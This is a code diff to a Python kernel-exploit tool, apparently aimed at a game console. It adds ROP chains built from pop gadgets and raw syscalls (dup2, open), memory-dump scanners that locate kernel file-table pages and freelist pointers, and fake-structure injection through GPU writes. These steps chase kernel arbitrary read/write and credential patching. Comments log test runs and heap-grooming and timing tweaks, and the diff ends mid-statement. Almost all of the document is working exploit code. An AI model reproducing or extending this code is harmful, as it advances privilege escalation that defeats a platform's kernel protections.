@@ -52,6 +52,20 @@ STAGE_A_OFF = 0x30000
 STAGE_B_OFF = 0x50000
 STAGE_SIZE = 0x10000
 REPORT_OFF = 0xF800
+# R11ca/cb/cc: on-boot settle antes del payload call (sysctl kern.proc list)
+FULL_BOOT_PROCS = 76
+KINFO_PROC_SIZE = 1096
+# R11cb: estado full = daemons presentes en la lista COMPLETA de kinfo
+# (el conteo solo dio falso positivo en moto-95: 76 transitorio -> 72 real).
+# R11ce: SceVideoCore2K (76o proc) llega 5.8-7.3 s despues del estado 75 y
+# no es necesario: moto-57 (75 procs, estos 4 marcadores, sin VideoCore2K)
+# dio getAppStatus OK + HEN_LIVE.  Esperar VideoCore2K competia con la vida
+# de pid 57 (7.3-10 s).  Gate = estos 4.
+FULL_BOOT_MARKERS = frozenset({'fs_cleaner.elf', 'SceDiscordDaemon',
+                               'SceVrTrackerDaemon', 'SceSystemLogger2'})
+F_PROCLIST = 0x13000      # arena libre 0x13000..0x2FFFF (antes de STAGE_A)
+PROCLIST_MAX = 0x1B000    # 100 kinfo_proc x 1096
+PROCLIST_CHUNK = 0x8000
 PAT_OFF = 0x2000
 IOV_OFF = 0x6000
 SV_OFF = 0x9000
@@ -794,6 +808,65 @@ def fgetfl_expected(flags):
     return (((f - 1) & 0xFFFFFFFF) + ((f >> 18) & 1)) & 0xFFFFFFFF
 
 
+LIFE_VIVO = 'VIVO'
+LIFE_SORDA = 'CONSOLA SORDA'
+LIFE_MUERTO = 'PROCESO MUERTO (kernel vivo)'
+
+
+def growth_levels():
+    """ZCode 29-dic: interim 2048-only rule (default).
+    MOTO_LEVELS=2048,4096,8192 re-enables the escalation ladder."""
+    import os as _os
+    _lvs = {2048: 6, 4096: 12, 8192: 24, 16384: 48}
+    _spec = (_os.environ.get('MOTO_LEVELS') or '2048').strip()
+    levels = []
+    for _x in _spec.split(','):
+        _x = _x.strip()
+        if _x.isdigit() and int(_x) in _lvs:
+            levels.append((int(_x), _lvs[int(_x)]))
+    return levels or [(2048, 6)]
+
+
+def classify_socket_life(nbytes, elapsed, timeout, tol=0.35):
+    """Socket life oracle (replaces ICMP ping).
+
+    report != 0          -> VIVO
+    0x0 en ~timeout      -> CONSOLA SORDA (no FIN: peer did not answer)
+    0x0 antes de timeout -> PROCESO MUERTO (kernel vivo) (FIN del peer)
+    """
+    if nbytes > 0:
+        return LIFE_VIVO
+    if elapsed >= timeout - tol:
+        return LIFE_SORDA
+    return LIFE_MUERTO
+
+
+# R11bq: run_growth_full catches transport exceptions internally; expose the
+# verdict here so exploit.py can override life_state after the call returns.
+LAST_TRANSPORT_VERDICT = None
+
+
+def classify_send_exception(exc):
+    """R11bp: life verdict when sendall/recv raises (no recv_n return).
+
+    ConnectionAborted/Reset/BrokenPipe or WSA 10053/10054 -> PROCESO MUERTO
+    (peer closed); timeout -> CONSOLA SORDA.  Unknown -> None (keep old).
+    """
+    name = type(exc).__name__
+    if name in ('ConnectionAbortedError', 'ConnectionResetError',
+                'BrokenPipeError'):
+        return LIFE_MUERTO
+    if name in ('timeout', 'TimeoutError'):
+        return LIFE_SORDA
+    wn = getattr(exc, 'winerror', None)
+    en = getattr(exc, 'errno', None)
+    if wn in (10053, 10054, 10058, 10061) or en in (32, 54, 104, 88):
+        return LIFE_MUERTO
+    if wn in (10060,) or en in (110,):
+        return LIFE_SORDA
+    return None
+
+
 def p756_find_slide(buf, length):
     known = [P756_SIG['STACK_CHK'], P756_SIG['RET1'], P756_SIG['RET2'],
              P756_SIG['LOCKCLS']]
@@ -818,110 +891,119 @@ def p756_find_slide(buf, length):
 
 
 def p756_scan(b, pages=P756_PAGES, size=P756_SZ):
+    """Vectorized donor scan (numpy); identical results to the legacy loop."""
+    import numpy as np
     res = {'pat': 0, 'zero': 0, 'kptr': 0, 'other': 0, 'pages': '',
            'cap4k': [], 'cap8k': [], 'cap16k': [], 'cap32k': [],
            'cap64k': [], 'tails': [], 'near': [],
            'ptrs': [], 'b': b, 'zcounts': []}
-    ps = []
-    PAT = P756_PAT
-    for pg in range(pages):
-        base = pg * size
-        pp = pz = pk = po = 0
-        tail8 = None
-        o0 = u64(b, base)
-        tail16 = u64(b, base + 16)
-        cap = u32(b, base)
-        if cap == 0x1000: res['cap4k'].append(pg)
-        if cap == 0x2000: res['cap8k'].append(pg)
-        if cap == 0x4000: res['cap16k'].append(pg)
-        if cap == 0x8000: res['cap32k'].append(pg)
-        if cap == 0x10000: res['cap64k'].append(pg)
-        for oo in range(0, size, 8):
-            x = u64(b, base + oo)
-            if x == PAT: pp += 1
-            elif x == 0: pz += 1
-            elif x >= 0x800000000: pk += 1; res['kptr'] += 1
-            else: po += 1; res['other'] += 1
-            if (x != 0 and (x & 0x3FFF) == 0 and
-                    0xFFFF800000000000 <= x < 0xFFFFFFFF00000000):
-                if len(res['ptrs']) < 20:
-                    res['ptrs'].append(f'p{pg}+0x{oo:x}=0x{x:x}')
-                if oo == 8:
-                    tail8 = x
-        kdirect = lambda v: 0xFFFFFF8000000000 <= v < 0xFFFFFFC000000000
-        tail_range = tail8 is not None and kdirect(tail8)
-        if tail_range and pz >= 2040:
-            strong = ((pz == 2046 and o0 == 0 and pk == 2 and po == 0 and
-                       (tail8 & 0x3FFF) == 0 and kdirect(tail16) and
-                       (tail16 & 0xFFF) == 8) or
-                      (pz == 2047 and o0 == 0 and pk == 1 and po == 0 and
-                       (tail8 & 0x3FFF) == 0 and tail16 == 0))
-            if len(res['tails']) < 16:
-                res['tails'].append({
-                    'pg': pg, 'off': 8, 'val': f'{tail8:x}', 'big': tail8,
-                    'zero': pz, 'o0': f'{o0:x}', 'tail16': f'{tail16:x}',
-                    'strong': strong})
-        elif tail8 is not None and pz >= 1900 and len(res['near']) < 8:
-            res['near'].append(
-                f'p{pg}:0x{tail8:x}:z{pz}:o0=0x{o0:x}:t16=0x{tail16:x}')
-        res['pat'] += pp; res['zero'] += pz
-        res['zcounts'].append(pz)
-        tag = '.'
-        if pp == size // 8: tag = 'A'
-        elif pz == size // 8: tag = 'Z'
-        elif pk > 0: tag = 'K'
-        elif po > 0: tag = 'O'
-        ps.append(tag)
-    res['pages'] = ''.join(ps)
+    if pages <= 0 or size < 0x18:
+        return res
+    nq = size // 8
+    need = pages * size
+    buf = b if len(b) >= need else bytes(b) + b'\x00' * (need - len(b))
+    q = np.frombuffer(buf, dtype=np.uint64, count=pages * nq).reshape(pages, nq)
+    is_pat = q == np.uint64(P756_PAT)
+    is_zero = q == 0
+    is_k = (q >= np.uint64(0x800000000)) & ~is_pat & ~is_zero
+    pp = is_pat.sum(axis=1)
+    pz = is_zero.sum(axis=1)
+    pk = is_k.sum(axis=1)
+    po = nq - pp - pz - pk
+    res['pat'] = int(pp.sum()); res['zero'] = int(pz.sum())
+    res['kptr'] = int(pk.sum()); res['other'] = int(po.sum())
+    res['zcounts'] = [int(x) for x in pz.tolist()]
+    cap = q[:, 0] & np.uint64(0xFFFFFFFF)
+    for val, key in ((0x1000, 'cap4k'), (0x2000, 'cap8k'),
+                     (0x4000, 'cap16k'), (0x8000, 'cap32k'),
+                     (0x10000, 'cap64k')):
+        res[key] = [int(x) for x in
+                    np.nonzero(cap == np.uint64(val))[0].tolist()]
+    pmask = ((q != 0) & ((q & np.uint64(0x3FFF)) == 0) &
+             (q >= np.uint64(0xFFFF800000000000)) &
+             (q < np.uint64(0xFFFFFFFF00000000)))
+    pi = np.argwhere(pmask)[:20]
+    res['ptrs'] = [f'p{int(r)}+0x{int(c) * 8:x}=0x{int(q[r, c]):x}'
+                   for r, c in pi]
+    t8 = q[:, 1]
+    t8_ok = ((t8 != 0) & ((t8 & np.uint64(0x3FFF)) == 0) &
+             (t8 >= np.uint64(0xFFFF800000000000)) &
+             (t8 < np.uint64(0xFFFFFFFF00000000)))
+    kd = ((t8 >= np.uint64(0xFFFFFF8000000000)) &
+          (t8 < np.uint64(0xFFFFFFC000000000)))
+    sel = t8_ok & kd & (pz >= 2040)
+    for pg in np.nonzero(sel)[0].tolist()[:16]:
+        pg = int(pg)
+        t8v = int(t8[pg]); o0v = int(q[pg, 0]); t16v = int(q[pg, 2])
+        pzv = int(pz[pg]); pkv = int(pk[pg]); pov = int(po[pg])
+        strong = ((pzv == 2046 and o0v == 0 and pkv == 2 and pov == 0 and
+                   (t8v & 0x3FFF) == 0 and
+                   0xFFFFFF8000000000 <= t16v < 0xFFFFFFC000000000 and
+                   (t16v & 0xFFF) == 8) or
+                  (pzv == 2047 and o0v == 0 and pkv == 1 and pov == 0 and
+                   (t8v & 0x3FFF) == 0 and t16v == 0))
+        res['tails'].append({
+            'pg': pg, 'off': 8, 'val': f'{t8v:x}', 'big': t8v,
+            'zero': pzv, 'o0': f'{o0v:x}', 'tail16': f'{t16v:x}',
+            'strong': strong})
+    near_sel = (~sel) & t8_ok & (pz >= 1900)
+    for pg in np.nonzero(near_sel)[0].tolist()[:8]:
+        pg = int(pg)
+        res['near'].append(
+            f'p{pg}:0x{int(t8[pg]):x}:z{int(pz[pg])}:o0=0x{int(q[pg, 0]):x}:'
+            f't16=0x{int(q[pg, 2]):x}')
+    tag = np.full(pages, 4, dtype=np.int8)
+    tag[po > 0] = 3
+    tag[pk > 0] = 2
+    tag[pz == nq] = 1
+    tag[pp == nq] = 0
+    res['pages'] = ''.join('AZKO.'[t] for t in tag.tolist())
     return res
 
 
 def p756_scan_targets(scan, region, first_dup, last_dup):
-    PAY0 = 0x20007FFFFFFFFFF
-    PAY1 = 0x4000000001FFFFF
+    """Vectorized target scan (numpy); identical tuples to the legacy loop."""
+    import numpy as np
+    PAY0 = np.uint64(0x20007FFFFFFFFFF)
+    PAY1 = np.uint64(0x4000000001FFFFF)
     b = scan['b']
     out = []
-    for pg in range(P756_PAGES):
-        base = pg * P756_SZ
-        phase = -1
-        for off in range(0, 0x2000 - 0x17, 8):
-            if (u64(b, base + off + 8) == PAY0 and
-                    u64(b, base + off + 0x10) == PAY1):
-                phase = off % 0x30
-                break
-        if phase < 0:
-            continue
-        counts = {}
-        total = 0
-        off = phase
-        while off + 0x30 <= P756_SZ:
-            q8 = u64(b, base + off + 8)
-            q10 = u64(b, base + off + 0x10)
-            fp = u64(b, base + off)
-            if q8 == PAY0 and q10 == PAY1 and 0x1000 < fp < M64:
-                counts[fp] = counts.get(fp, 0) + 1
-                total += 1
-            off += 0x30
+    if not b:
+        return out
+    need = P756_PAGES * P756_SZ
+    buf = b if len(b) >= need else bytes(b) + b'\x00' * (need - len(b))
+    nq = P756_SZ // 8
+    q = np.frombuffer(buf, dtype=np.uint64,
+                      count=P756_PAGES * nq).reshape(P756_PAGES, nq)
+    m0 = q == PAY0
+    m1 = q == PAY1
+    row = m0[:, 1:nq - 2] & m1[:, 2:nq - 1]
+    k_lim = ((0x2000 - 0x17) - 1) // 8
+    head = row[:, :k_lim + 1]
+    for pg in np.nonzero(head.any(axis=1))[0].tolist():
+        pg = int(pg)
+        ph_k = int(np.argmax(head[pg])) % 6
+        ks = np.arange(ph_k, 2043, 6)
+        ok = row[pg, ks]
+        fps = q[pg, ks[ok]]
+        good = (fps > np.uint64(0x1000)) & (fps < np.uint64(M64))
+        fpg = fps[good].tolist()
+        total = len(fpg)
         if total < 30:
             continue
+        counts = {}
+        for v in fpg:
+            counts[v] = counts.get(v, 0) + 1
         bestfp = None; bestcount = 0
         for k, v in counts.items():
             if v > bestcount:
                 bestfp = k; bestcount = v
         if bestcount < 30:
             continue
-        s = -1
-        off = phase
-        while off + 0x30 <= P756_SZ:
-            q8 = u64(b, base + off + 8)
-            q10 = u64(b, base + off + 0x10)
-            fp = u64(b, base + off)
-            if q8 == PAY0 and q10 == PAY1 and fp == bestfp:
-                s = off
-                break
-            off += 0x30
-        if s < 0:
+        hit = np.nonzero(fps == np.uint64(bestfp))[0]
+        if not len(hit):
             continue
+        s = int(ks[ok][int(hit[0])] * 8)
         cands = []
         seen = set()
         for k in range(193):
@@ -937,15 +1019,25 @@ def p756_scan_targets(scan, region, first_dup, last_dup):
                     seen.add(fd); cands.append(fd)
         if not cands:
             continue
-        out.append({'region': region, 'pg': pg, 's': s, 'fp': bestfp,
+        out.append({'region': region, 'pg': pg, 's': s, 'fp': int(bestfp),
                     'count': bestcount, 'total': total, 'cands': cands})
     return out
 
 
 
-def _save_dump(name, data):
-    """R11al: guarda dumps en Windows (E:\tmp\opencode) con fallbacks."""
+def _run_tag():
     import os
+    return (os.environ.get('MOTO_RUN') or time.strftime('%H%M%S')).strip()
+
+
+def _save_dump(name, data):
+    """R11al: guarda dumps en Windows (E:\tmp\opencode) con fallbacks.
+    ZCode 29-dic: only when MOTO_SAVEDUMP=1; growth dumps are named
+    growth_{level}_{run}.bin so consecutive runs do not overwrite each other."""
+    import os
+    if os.environ.get('MOTO_SAVEDUMP', '0').strip().lower() not in (
+            '1', 'true', 'yes', 'on'):
+        return None
     for d in (r'E:\tmp\opencode', '/tmp/opencode', os.path.expanduser('~'),
               '.'):
         try:
@@ -1089,6 +1181,21 @@ class GpuPort:
             r.qw(STUB)
         if out_last is not None:
             self.store(r, out_last)
+
+    def emit_dup2_raw(self, r, oldfd, fds):
+        """PASO5: compact dup2(90, oldfd, fd) for each target fd (7 qwords).
+        Syscall 90 has no libkernel_sys stub in SYSCALL_STUBS -> clean_syscall
+        with rax populated by pop gadget.  Used to re-point live fdtable rows
+        in [L/2,L) to a fresh source file object without GPU readback."""
+        POP_RAX = self.LC + _r.LC_POP_RAX
+        POP_RDI = self.LC + _r.LC_POP_RDI
+        POP_RSI = self.LC + _r.LC_POP_RSI
+        CLEAN = self.LK + _r.LK['clean_syscall']
+        for fd in fds:
+            r.qw(POP_RAX); r.qw(90)
+            r.qw(POP_RDI); r.qw(oldfd)
+            r.qw(POP_RSI); r.qw(fd)
+            r.qw(CLEAN)
 
     def init_session(self):
         init_stage = build_gpu_init_rop(self.N, self.LC, self.LK,
@@ -2173,6 +2280,93 @@ class GpuPort:
               f'getrlimit_now cur={v[3]} max={v[4]}')
         return ok
 
+    def _open_live_source(self):
+        """PASO5: open a NEW /dev/zero -> new struct file -> new fp.  Must be
+        done AFTER growth retired the old table so retired rows keep old fps."""
+        q = self.q
+        path_slots = []
+        def mkpath(slot):
+            path_slots.append(slot)
+        def build(stage_addr, next_addr):
+            r = self.new_rop(stage_addr)
+            rep = self.rep_addr(stage_addr)
+            _open_placeholder(r, mkpath, 0, rep + 0x00)  # O_RDONLY
+            self.store_errno(r, rep + 0x08)
+            self.finish(r, stage_addr, next_addr, 0x10)
+            off = r.place(b'/dev/zero\x00')
+            for slot in path_slots:
+                r.set(slot, r.addr(off))
+            return wrap(r.build(), stage_addr)
+        rep = self.send_and_wait(self.cur_stage, build, b'', 0x10, timeout=10)
+        if len(rep) != 0x10:
+            print(f'    live: open new source report missing ({len(rep)}B)')
+            return None
+        fd = s64(struct.unpack('<Q', rep[:8])[0])
+        err = u32(rep, 8)
+        if fd < 0:
+            print(f'    live: open new /dev/zero failed fd={fd} errno={err}')
+            return None
+        q['liveFd'] = fd
+        print(f'    live: open new /dev/zero source newFd={fd} (errno={err})')
+        return fd
+
+    def _dup2_range(self, oldfd, lo, hi, close_new=True, chunk=1024):
+        """PASO5: dup2(oldfd, fd) for fd in [lo,hi), chunked stages.
+        Last chunk stores last dup2 ret and (if close_new) closes oldfd after
+        the range is duplicated so fd numbering stays compact."""
+        q = self.q
+        fds = list(range(lo, hi))
+        if not fds:
+            print(f'    live: empty dup2 range [{lo},{hi})')
+            return True
+        total = len(fds)
+        for off in range(0, total, chunk):
+            part = fds[off:off + chunk]
+            last = (off + chunk >= total)
+            need = 0x18 if (last and close_new) else 0x8
+            def build(stage_addr, next_addr, part=part, last=last, need=need):
+                r = self.new_rop(stage_addr)
+                rep = self.rep_addr(stage_addr)
+                self.emit_dup2_raw(r, oldfd, part)
+                self.store(r, rep + 0x00)
+                if last and close_new:
+                    self.sc(r, 6, oldfd, out=rep + 0x08)
+                self.finish(r, stage_addr, next_addr, need)
+                return wrap(r.build(), stage_addr)
+            rep = self.send_and_wait(self.cur_stage, build, b'', need,
+                                     timeout=25)
+            if len(rep) != need:
+                print(f'    live: dup2 chunk [{part[0]},{part[-1]}] report '
+                      f'missing ({len(rep)}B/{need}B)')
+                return False
+            v = struct.unpack('<3Q' if need == 0x18 else '<Q', rep)
+            if s64(v[0]) != part[-1]:
+                print(f'    live: dup2 chunk [{part[0]},{part[-1]}] bad ret '
+                      f'{s64(v[0])} (want {part[-1]})')
+                return False
+            if need == 0x18 and s64(v[1]) != 0:
+                print(f'    live: close newFd {oldfd} failed ret={s64(v[1])}')
+                return False
+        if close_new:
+            q['liveFd'] = -1
+        return True
+
+    def _swap_live_source(self, level):
+        """PASO5: after growth to level L retired old tables (old fps only),
+        open a new source and dup2 it over fds [L/2,L) in the live table."""
+        lo = level // 2; hi = level
+        fd = self._open_live_source()
+        if fd is None:
+            return False
+        print(f'    live: level={level} dup2 newFd={fd} -> fds [{lo},{hi}) '
+              f'({hi - lo} fds); fpNuevo live-by-construction')
+        if not self._dup2_range(fd, lo, hi, close_new=True):
+            return False
+        self.q['liveRange'] = (lo, hi)
+        print(f'    live: level={level} range [{lo},{hi}) updated; '
+              f'newFd closed; retired tables keep old fps')
+        return True
+
     def run_growth_experiment(self):
         """Free donors then escalate fd-table growth at 1024/2048/4096/8192.
         After each post-free retirement, dump donors, accept strong or weak
@@ -2198,9 +2392,11 @@ class GpuPort:
         print('    grow: free mprotect/trunc: ' + ' '.join(f'{s64(x)}' for x in v))
         if any(s64(x) != 0 for x in v):
             return False
-
-        # R11aq: probe/raise RLIMIT_NOFILE so the 16384 boundary can retire
-        # the 16384 table (dup16384 failed with the old 8192-open cap).
+        # R11bo: R11bi moved limits before free and R11bj put dup700 inside
+        # this free stage; on the 2048-no-tail -> 4096 path every such run
+        # died at the first page verify (58b/59b 0/2), while pre-R11bi
+        # survived (34/49/45b/35c/36b).  Restore the post-free stage
+        # boundary: free -> limits/getrlimit stage -> dup stages.
         lim = self._get_nofile_limit()
         if lim and lim['ret'] == 0:
             need = 16384 + 16
@@ -2210,16 +2406,26 @@ class GpuPort:
                     newmax = need if maxl == M64 else maxl
                     self._set_nofile_limit(need, newmax)
                 else:
+                    # R11bk: ensure_fd_limit sysctl(202,{1,27}) gives
+                    # ENOENT and sysctlbyname ABI is invalid; setrlimit
+                    # (16400) ret=0 but clamps to 12555 and lowers the
+                    # current 13952 limit.  Do not raise/scan; just log.
                     print(f'    limits: RLIMIT_NOFILE hard max={maxl} < '
-                          f'{need}; 16384 boundary likely fails')
+                          f'{need}; 16384 boundary unavailable (no sysctl)')
         # R11aq: grow1024 never produced a tail in any run (chunks=3 marker
         # absent); skipping its dump/scan saves ~0.7s of kill exposure.
         # Crossing 1024 still happens inside _dup_to_boundary(2048):
         # 2048 retires chunks=6, 4096 chunks=12, 8192 chunks=24.  The 16384
         # extension (chunks=48) is best-effort; failure stops cleanly.
-        levels = [(2048, 6), (4096, 12), (8192, 24), (16384, 48)]
+        # ZCode 29-dic: interim 2048-only rule.  Default stops cleanly if
+        # 2048 has no fresh tail; MOTO_LEVELS=2048,4096,8192 re-enables.
+        import os as _os
+        levels = growth_levels()
+        print(f'    grow: levels={levels} '
+              f'(MOTO_LEVELS={(_os.environ.get("MOTO_LEVELS") or "2048")})')
         prev_tail = None; prev_found = False; known_bigs = set()
-        saved_tail = None; saved_chunks = None
+        saved_tail = None; saved_chunks = None; prev_dst = None
+        prev_fps = None
         for target, chunks in levels:
             if not self._dup_to_boundary(target):
                 if target > 8192:
@@ -2227,15 +2433,62 @@ class GpuPort:
                           f'(dup/fd limit); stopping growth')
                     break
                 return False
+            # R11bs: extend PASO5 live-by-construction to the FIRST level
+            # (2048) too.  There is no previous dump, so take a pre-swap donor
+            # dump to learn the old fps; then swap [L/2,L) to a new source
+            # AFTER growth retired the old table.  Main dump after swap: the
+            # new fp is absent from the pre-swap dump and from retired tables
+            # (retired before swap) -> liveFps={fpNuevo}; old-fp targets are
+            # dropped, so no stale page is ever injected (fixes 76 death vs
+            # 78 stale-restore HEN-FAIL tension).
+            if prev_fps is None:
+                pre_dst = self._dump_donors(f'grow{target}_pre')
+                if pre_dst is None:
+                    return False
+                pre_tg = (
+                    p756_scan_targets({'b': pre_dst[:P756_VPLEN]}, 'c2',
+                                      q['firstDup'], q['lastDup']) +
+                    p756_scan_targets({'b': pre_dst[P756_VPLEN:]}, 'c1',
+                                      q['firstDup'], q['lastDup']))
+                pre_fps = {t['fp'] for t in pre_tg
+                           if t.get('fp') is not None}
+                if pre_fps:
+                    prev_fps = pre_fps
+                    print(f'    grow{target}: pre-swap old fps={len(pre_fps)} '
+                          f'(R11bs live discriminator)')
+                else:
+                    print(f'    grow{target}: pre-swap dump found no fps; '
+                          f'legacy fallback')
+            # PASO5/R11bs: growth retired the old table (old fps only); now
+            # open a NEW source and dup2 fds [L/2,L) in the live table.
+            if prev_fps is not None:
+                if not self._swap_live_source(target):
+                    print(f'    grow{target}: live source swap failed')
+                    return False
             # confirm growth happened (lastDup >= target)
             dst = self._dump_donors(f'grow{target}')
             if dst is None:
                 return False
-            sp = _save_dump(f'growth_{target}.bin', dst)
+            # R11bn: pages that changed since the previous boundary dump are
+            # freshly allocated kernel objects (likely the new live fdtable);
+            # unchanged pages are retired/stale and may sit on free lists.
+            # Remember fresh pages so setup_exploit verifies/injects them
+            # first (moto-58b died reading stale c2:p172 before fresh p300).
+            fresh_pages = set()
+            if prev_dst is not None and len(prev_dst) == len(dst):
+                for reg, roff in (('c2', 0), ('c1', P756_VPLEN)):
+                    for pg in range(P756_PAGES):
+                        off = roff + pg * P756_SZ
+                        if prev_dst[off:off + P756_SZ] != dst[off:off + P756_SZ]:
+                            fresh_pages.add((reg, pg))
+            q['freshPages'] = fresh_pages
+            prev_dst = dst
+            sp = _save_dump(f'growth_{target}_{_run_tag()}.bin', dst)
             if sp:
                 print(f'    grow{target}: dump saved {sp}')
             else:
-                print(f'    grow{target}: save failed (no writable dir)')
+                print(f'    grow{target}: dump not saved '
+                      f'(MOTO_SAVEDUMP!=1 or no writable dir)')
             c2 = p756_scan(dst[:P756_VPLEN])
             c1 = p756_scan(dst[P756_VPLEN:])
             for reg, sc in (('c2', c2), ('c1', c1)):
@@ -2251,8 +2504,21 @@ class GpuPort:
                 t = self._find_growth_tail(c1, 'c1', chunks, exp_prev,
                                            known_bigs)
                 fresh = t is not None
-            nt = len(p756_scan_targets(c2, 'c2', q['firstDup'], q['lastDup'])) + \
-                 len(p756_scan_targets(c1, 'c1', q['firstDup'], q['lastDup']))
+            tg_c2 = p756_scan_targets(c2, 'c2', q['firstDup'], q['lastDup'])
+            tg_c1 = p756_scan_targets(c1, 'c1', q['firstDup'], q['lastDup'])
+            nt = len(tg_c2) + len(tg_c1)
+            cur_fps = {t['fp'] for t in (tg_c2 + tg_c1)
+                       if t.get('fp') is not None}
+            if prev_fps is None:
+                live_fps = set()
+                q['liveMode'] = False
+            else:
+                q['liveMode'] = True
+                # If the previous dump had no fp at all we cannot classify
+                # old vs new safely -> skip injection rather than risk stale.
+                live_fps = (cur_fps - prev_fps) if prev_fps else set()
+            q['liveFps'] = live_fps
+            prev_fps = (set(prev_fps) if prev_fps is not None else set()) | cur_fps
             reuse = False; tc = chunks
             if not fresh and saved_tail is not None:
                 # R11aq: reuse an earlier tail's scratch page (k24 VA) when
@@ -2275,7 +2541,8 @@ class GpuPort:
                      if t else None)
             print(f'    grow{target}: chunks={chunks} lastDup={q["lastDup"]} '
                   f'c2tails={len(c2["tails"])} c1tails={len(c1["tails"])} '
-                  f'targets={nt} found_tail={tdesc}')
+                  f'targets={nt} liveMode={q["liveMode"]} '
+                  f'liveFps={len(live_fps)} found_tail={tdesc}')
             if t is None:
                 prev_found = False
                 continue
@@ -2291,17 +2558,29 @@ class GpuPort:
                 prev_found = False; prev_tail = None
                 continue
             print(f'    grow{target}: forced tail ready note={q.get("note")}')
-            if not self.run_inject_probe():
-                print(f'    grow{target}: injection/probe failed')
-                return False
-            if not self.run_probe_and_read():
-                # R11am: all injected target pages were stale (retired tables);
-                # the live table was not among the dumped donor pages.  Keep
-                # growing (4096/8192/16384) instead of abandoning the run.
-                # R11ay: fcntl=-1 (0xffffffff) on candidate fds means we
-                # injected a live fdtable page with an invalid fake struct
-                # (wrong tail k24); the next table growth would copy the
-                # corruption.  Restore injected targets before continuing.
+            orig_targets = list(q.get('targets', []))
+            tails = q.get('tails', [])
+            failed_stale = False
+            for ti in range(max(1, len(tails))):
+                if ti > 0:
+                    tti = tails[ti]
+                    tci = tti.get('chunks', tc)
+                    self.apply_tail(ti, tci)
+                    q['targets'] = list(orig_targets)
+                    print(f'    grow{target}: tail retry {ti + 1}/'
+                          f'{len(tails)} note={q.get("note")}')
+                if not self.run_inject_probe():
+                    print(f'    grow{target}: injection/probe failed')
+                    return False
+                if self.run_probe_and_read():
+                    print(f'    grow{target}: ARW SUCCESS hitFd={q.get("hitFd")} '
+                          f'credOk={q.get("credOk")} '
+                          f'staticRetsOk={q.get("staticRetsOk")}')
+                    q['growthArwOk'] = True
+                    return True
+                # R11am: injected pages were stale (retired tables); keep
+                # growing (4096/8192).  R11ay: fcntl=-1 means invalid tail
+                # k24 -> restore before next tail / growth.
                 raw_p = q.get('lastProbeRaw', [])
                 bad_probe = any(x == 0xFFFFFFFF for x in raw_p)
                 if bad_probe or q.get('hitFd', -1) >= 0:
@@ -2313,17 +2592,18 @@ class GpuPort:
                     except Exception as e:
                         print(f'    grow{target}: restore failed: {e}')
                         return False
-                print(f'    grow{target}: probe/cred/static failed; '
-                      f'continuing growth (targets were stale)')
-                q['exploitReady'] = False
-                q['growthArwOk'] = False
-                q['credOk'] = False
-                prev_found = False; prev_tail = None
-                continue
-            print(f'    grow{target}: ARW SUCCESS hitFd={q.get("hitFd")} '
-                  f'credOk={q.get("credOk")} staticRetsOk={q.get("staticRetsOk")}')
-            q['growthArwOk'] = True
-            return True
+                    q['targets'] = list(orig_targets)
+                if bad_probe and ti + 1 < len(tails):
+                    continue
+                failed_stale = True
+                break
+            print(f'    grow{target}: probe/cred/static failed; '
+                  f'continuing growth (targets were stale)')
+            q['exploitReady'] = False
+            q['growthArwOk'] = False
+            q['credOk'] = False
+            prev_found = False; prev_tail = None
+            continue
         print('    grow: no usable tail at any growth level; '
               'vfork disabled -> stop cleanly (relaunch)')
         return True
@@ -2605,8 +2885,17 @@ class GpuPort:
                     0 if c['region'] == 'c2' else 1,
                     c['pg'])
         cand.sort(key=cand_key)
-        strict = ([tail_override] if tail_override is not None
-                  else [c for c in cand if c['strong']])
+        if tail_override is not None:
+            # R11bi: keep other strong tails at this boundary as fallbacks
+            # (e.g. 11bg had 2 strong tails; first k24 was invalid).
+            strict = [tail_override]
+            for c in cand:
+                if (c['strong'] and
+                        (c['region'], c['pg']) !=
+                        (tail_override['region'], tail_override['pg'])):
+                    strict.append(c)
+        else:
+            strict = [c for c in cand if c['strong']]
         q['tails'] = strict
         q['leakCand'] = [c['desc'] for c in cand]
         q['leak'] = strict[0]['desc'] if strict else 'none'
@@ -2634,7 +2923,21 @@ class GpuPort:
             if tc['count'] < 150 or (tc['total'] - tc['count']) > 8:
                 continue
             targets.append(tc)
-        targets.sort(key=lambda t: (0 if t.get('base') else 1, -t['count']))
+        fresh_set = q.get('freshPages', set())
+        live_set = q.get('liveFps', set())
+        live_mode = bool(q.get('liveMode'))
+        for t in targets:
+            t['fresh'] = (t['region'], t['pg']) in fresh_set
+            t['live'] = live_mode and (t['fp'] in live_set)
+        # PASO5: live-by-construction (new fp not in previous dumps) first;
+        # when liveMode is active drop old-fp targets (retired or unproven).
+        # R11bn fresh stays only as fallback for non-liveMode (first level).
+        live_targets = [t for t in targets if t.get('live')]
+        if live_mode:
+            targets = live_targets
+        targets.sort(key=lambda t: (0 if t.get('base') else 1,
+                                    0 if t.get('live') else 1,
+                                    0 if t.get('fresh') else 1, -t['count']))
         q['targets'] = targets[:P756_MAX_TARGETS]
         cand_set = set()
         for tg in q['targets']:
@@ -2645,13 +2948,17 @@ class GpuPort:
         q['candFds'] = cand_sorted
         q['injOk'] = 0; q['injN'] = 0; q['basePath'] = base_path
         tb = q['targets'][0] if q['targets'] else None
+        nfresh = sum(1 for t in q['targets'] if t.get('fresh'))
+        nlive = sum(1 for t in q['targets'] if t.get('live'))
         print(f'    setup: cand={len(cand)} strict={len(strict)} '
-              f'targets={len(q["targets"])} candFds={len(q["candFds"])} '
-              f'basePath={base_path}')
+              f'targets={len(q["targets"])} live={nlive} '
+              f'fresh={nfresh} liveMode={live_mode} '
+              f'candFds={len(q["candFds"])} basePath={base_path}')
         for t in q['targets'][:10]:
             print(f'      tgt {t["region"]}:p{t["pg"]} s=0x{t["s"]:x} '
-                  f'cnt={t["count"]} base={t.get("base", False)} '
-                  f'cands={t["cands"][:6]}')
+                  f'cnt={t["count"]} live={t.get("live", False)} '
+                  f'fresh={t.get("fresh", False)} '
+                  f'base={t.get("base", False)} cands={t["cands"][:6]}')
         if strict and tb:
             tc = (chunks_override if chunks_override is not None
                   else strict[0].get('chunks', tail_chunks))
@@ -2786,7 +3093,13 @@ class GpuPort:
                    p24pg * P756_SZ)
         q['p24Addr'] = p24Addr
         q['exploitReady'] = True
-        q['pm4W24'] = make_pm4_write(P756_SRC, p24Addr)
+        # R11bm: tail page is a buddy/free page with kernel freelist
+        # pointers at offsets 8/16 (pz2046: q0=0, q1=kptr, q2=kptr).
+        # Never overwrite page offsets 0x00..0x1F: preserve the freelist
+        # links so allocator traversal cannot crash.  Slots live in
+        # 0x0020..0x2F2C; write from +0x20, size 0x2FE0.
+        q['pm4W24'] = make_pm4_write(P756_SRC + 0x20, p24Addr + 0x20,
